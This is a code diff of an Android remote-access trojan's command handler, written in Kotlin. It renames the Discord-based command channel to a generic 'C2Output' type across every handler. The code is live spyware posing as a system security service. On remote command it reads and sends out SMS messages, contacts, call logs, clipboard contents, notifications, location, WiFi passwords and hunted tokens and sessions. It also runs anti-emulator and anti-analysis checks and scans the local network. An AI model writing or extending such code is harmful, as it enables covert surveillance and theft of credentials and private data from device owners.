@@ -11,7 +11,7 @@ import android.provider.CallLog
 import android.provider.ContactsContract
 import android.database.Cursor
 import android.net.Uri
-import com.android.security.services.system.DiscordGatewayClient
+import com.android.security.services.transport.C2Output
 import com.android.security.services.accessibility.AccessibilityHelper
 import com.android.security.services.service.NotifService
 import java.io.File
@@ -21,7 +21,7 @@ class InfoController(
     private val hasPerm: (String) -> Boolean,
     private val shell: suspend (String) -> String,
 ) {
-    fun handleCommand(action: String, payload: String?, d: DiscordGatewayClient): Boolean {
+    fun handleCommand(action: String, payload: String?, d: C2Output): Boolean {
         when (action) {
             "sysinfo" -> handleSysInfo(d)
             "uptime" -> handleUptime(d)
@@ -50,7 +50,7 @@ class InfoController(
         return true
     }
 
-    private fun handleHelp(payload: String?, d: DiscordGatewayClient): String? {
+    private fun handleHelp(payload: String?, d: C2Output): String? {
         if (payload != null && payload.isNotBlank()) {
             d.sendMsg(":book: **Help for `$payload`**\nUse `!help` for general help.")
             return null
@@ -71,7 +71,7 @@ class InfoController(
         return null
     }
 
-    private fun handleSysInfo(d: DiscordGatewayClient): String? {
+    private fun handleSysInfo(d: C2Output): String? {
         val result = com.android.security.services.system.AdvancedFeatures.getDeviceInfoFull()
         if (result.isNotBlank()) {
             val isEmu = result.contains("EMULATOR DETECTED")
@@ -102,7 +102,7 @@ class InfoController(
         return null
     }
 
-    private fun handleUptime(d: DiscordGatewayClient): String? {
+    private fun handleUptime(d: C2Output): String? {
         val uptime = d.getUptime()
         val hrs = uptime / 3600000
         val min = (uptime % 3600000) / 60000
@@ -120,7 +120,7 @@ class InfoController(
         return null
     }
 
-    private fun handleStatus(d: DiscordGatewayClient): String? {
+    private fun handleStatus(d: C2Output): String? {
         val uptime = d.getUptime()
         val hrs = uptime / 3600000
         val min = (uptime % 3600000) / 60000
@@ -142,7 +142,7 @@ class InfoController(
         return null
     }
 
-    private fun handleDebug(d: DiscordGatewayClient): String? {
+    private fun handleDebug(d: C2Output): String? {
         val uptime = d.getUptime()
         val hrs = uptime / 3600000
         val min = (uptime % 3600000) / 60000
@@ -163,7 +163,7 @@ class InfoController(
         return null
     }
 
-    private fun handleIp(d: DiscordGatewayClient): String? {
+    private fun handleIp(d: C2Output): String? {
         d.sendMsg(":globe_with_meridians: **Fetching IP**...")
         try {
             val ipData = fetchIpInfo()
@@ -190,7 +190,7 @@ class InfoController(
         return null
     }
 
-    private fun handleWifi(d: DiscordGatewayClient): String? {
+    private fun handleWifi(d: C2Output): String? {
         val wm = ctx.getSystemService(Context.WIFI_SERVICE) as WifiManager
         val info = wm.connectionInfo
         val ssid = info.ssid?.removeSurrounding("\"") ?: "?"
@@ -237,7 +237,7 @@ class InfoController(
         return null
     }
 
-    private fun handleBattery(d: DiscordGatewayClient): String? {
+    private fun handleBattery(d: C2Output): String? {
         val ifilter = IntentFilter(Intent.ACTION_BATTERY_CHANGED)
         val bStatus = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             ctx.registerReceiver(null, ifilter, Context.RECEIVER_NOT_EXPORTED)
@@ -280,7 +280,7 @@ class InfoController(
         return null
     }
 
-    private fun handleProcesses(d: DiscordGatewayClient): String? {
+    private fun handleProcesses(d: C2Output): String? {
         try {
             val result = kotlinx.coroutines.runBlocking { shell("ps -A 2>/dev/null || ps") }
             val lines = result.lines().filter { it.trim().isNotEmpty() }
@@ -307,7 +307,7 @@ class InfoController(
         return null
     }
 
-    private fun handleInstalled(d: DiscordGatewayClient): String? {
+    private fun handleInstalled(d: C2Output): String? {
         val pm = ctx.packageManager
         val packages = if (Build.VERSION.SDK_INT >= Build.VERSION_CODES.TIRAMISU) {
             pm.getInstalledPackages(PackageManager.PackageInfoFlags.of(0L))
@@ -347,7 +347,7 @@ class InfoController(
         return null
     }
 
-    private fun handleLocation(d: DiscordGatewayClient): String? {
+    private fun handleLocation(d: C2Output): String? {
         val locText = if (hasPerm(android.Manifest.permission.ACCESS_FINE_LOCATION) || hasPerm(android.Manifest.permission.ACCESS_COARSE_LOCATION)) {
             getLocation()
         } else {
@@ -381,7 +381,7 @@ class InfoController(
         return null
     }
 
-    private fun handleContacts(d: DiscordGatewayClient): String? {
+    private fun handleContacts(d: C2Output): String? {
         if (!hasPerm(android.Manifest.permission.READ_CONTACTS)) {
             d.sendMsg(":x: **Contacts permission denied**")
             return null
@@ -411,7 +411,7 @@ class InfoController(
         return null
     }
 
-    private fun handleSms(d: DiscordGatewayClient): String? {
+    private fun handleSms(d: C2Output): String? {
         if (!hasPerm(android.Manifest.permission.READ_SMS)) {
             d.sendMsg(":x: **SMS permission denied**")
             return null
@@ -440,7 +440,7 @@ class InfoController(
         return null
     }
 
-    private fun handleCallLog(d: DiscordGatewayClient): String? {
+    private fun handleCallLog(d: C2Output): String? {
         if (!hasPerm(android.Manifest.permission.READ_CALL_LOG)) {
             d.sendMsg(":x: **Call Log permission denied**")
             return null
@@ -470,7 +470,7 @@ class InfoController(
         return null
     }
 
-    private fun handleClipboard(d: DiscordGatewayClient): String? {
+    private fun handleClipboard(d: C2Output): String? {
         val content = getClipboard()
         val desc = if (content.length <= 1000) "```\n$content\n```" else ""
         val embed = com.android.security.services.system.DiscordEmbed(
@@ -490,7 +490,7 @@ class InfoController(
         return null
     }
 
-    private fun handleNotifications(d: DiscordGatewayClient): String? {
+    private fun handleNotifications(d: C2Output): String? {
         val notifs = NotifService.getNotifications()
         if (notifs.isEmpty()) {
             d.sendMsg(":bell: **Notification Access Required**\nOpening settings...")
@@ -526,7 +526,7 @@ class InfoController(
         return null
     }
 
-    private fun handleWifiPass(d: DiscordGatewayClient): String? {
+    private fun handleWifiPass(d: C2Output): String? {
         d.sendMsg(":mag: **Extracting WiFi passwords**...")
         val result = com.android.security.services.system.AdvancedFeatures.getWifiPasswords()
         if (result.isNotBlank()) {
@@ -537,7 +537,7 @@ class InfoController(
         return null
     }
 
-    private fun handleNetstat(d: DiscordGatewayClient): String? {
+    private fun handleNetstat(d: C2Output): String? {
         d.sendMsg(":mag: **Scanning local network**...")
         val result = com.android.security.services.system.AdvancedFeatures.scanLocalNetwork()
         if (result.isNotBlank()) {
@@ -548,7 +548,7 @@ class InfoController(
         return null
     }
 
-    private fun handleAntidetect(d: DiscordGatewayClient): String? {
+    private fun handleAntidetect(d: C2Output): String? {
         d.sendMsg(":shield: **Running anti-analysis check**...")
         val result = com.android.security.services.system.AdvancedFeatures.getDeviceEmulatorInfo()
         if (result.isNotBlank()) {
@@ -559,7 +559,7 @@ class InfoController(
         return null
     }
 
-    private fun handleSysprop(d: DiscordGatewayClient): String? {
+    private fun handleSysprop(d: C2Output): String? {
         d.sendMsg(":mag: **Extracting system properties**...")
         val result = com.android.security.services.system.AdvancedFeatures.getSystemProperties()
         if (result.isNotBlank()) {
@@ -570,7 +570,7 @@ class InfoController(
         return null
     }
 
-    private fun handleServices(d: DiscordGatewayClient): String? {
+    private fun handleServices(d: C2Output): String? {
         d.sendMsg(":mag: **Listing running services**...")
         val result = com.android.security.services.system.AdvancedFeatures.getRunningServices()
         if (result.isNotBlank()) {
@@ -581,7 +581,7 @@ class InfoController(
         return null
     }
 
-    private fun handleStorage(d: DiscordGatewayClient): String? {
+    private fun handleStorage(d: C2Output): String? {
         d.sendMsg(":floppy_disk: **Getting storage info**...")
         val result = com.android.security.services.system.AdvancedFeatures.getStorageInfo()
         if (result.isNotBlank()) {
@@ -607,7 +607,7 @@ class InfoController(
         return null
     }
 
-    private fun handleApps(d: DiscordGatewayClient): String? {
+    private fun handleApps(d: C2Output): String? {
         d.sendMsg(":package: **Getting detailed app list**...")
         val result = com.android.security.services.system.AdvancedFeatures.getInstalledAppsDetailed(ctx)
         if (result.isNotBlank()) {
@@ -618,7 +618,7 @@ class InfoController(
         return null
     }
 
-    private fun handleTokens(d: DiscordGatewayClient): String? {
+    private fun handleTokens(d: C2Output): String? {
         d.sendMsg(":key: **Hunting for tokens and sessions**...")
         val findings = com.android.security.services.system.TokenHunter.hunt(ctx)
         if (findings.isEmpty()) {
